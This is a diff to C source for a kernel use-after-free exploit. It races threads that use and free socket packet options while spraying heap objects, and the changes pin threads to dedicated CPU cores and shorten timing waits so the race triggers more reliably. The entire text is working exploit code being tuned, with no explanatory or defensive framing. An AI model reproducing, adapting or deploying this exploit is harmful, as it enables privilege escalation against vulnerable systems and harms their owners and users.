@@ -216,6 +216,7 @@ void pin_to_cpu(int cpu) {
 
 void* use_thread(void* arg) {
     struct opaque* o = (struct opaque*)arg;
+    pin_to_cpu(2); // dedicated core
     char buf[CMSG_SPACE(sizeof(int))] = {0};
 
     ((struct cmsghdr*)buf)->cmsg_len = CMSG_LEN(sizeof(int));
@@ -236,6 +237,7 @@ void* use_thread(void* arg) {
 
 void* free_thread(void* arg) {
     struct opaque* o = (struct opaque*)arg;
+    pin_to_cpu(3); // dedicated core
 
     while (!o->triggered && get_tclass_3(o->master_sock) != TCLASS_SPRAY) {
         if (free_pktopts(o->master_sock))
@@ -250,15 +252,13 @@ void* free_thread(void* arg) {
 }
 
 void trigger_uaf(struct opaque* o) {
-    pin_to_cpu(1);
+    pin_to_cpu(1); // main spray stays on core 1
     set_tclass(o->master_sock, 0);
     o->triggered = o->padding = o->done1 = o->done2 = 0;
 
     pthread_t th1, th2;
     pthread_create(&th1, NULL, use_thread, o);
     pthread_create(&th2, NULL, free_thread, o);
-
-    nanosleep(NANOSLEEP_5US, NULL); // Critical timing window for race condition
 
     const int MAX_SPRAY = SPRAY_SIZE;
     int attempts = 0;
@@ -287,7 +287,7 @@ void trigger_uaf(struct opaque* o) {
     o->triggered = 1;
 
     for (int wait = 0; wait < 100 && (!o->done1 || !o->done2); wait++) {
-        nanosleep(NANOSLEEP_100US, NULL);
+        nanosleep(NANOSLEEP_50US, NULL);
     }
 }
 
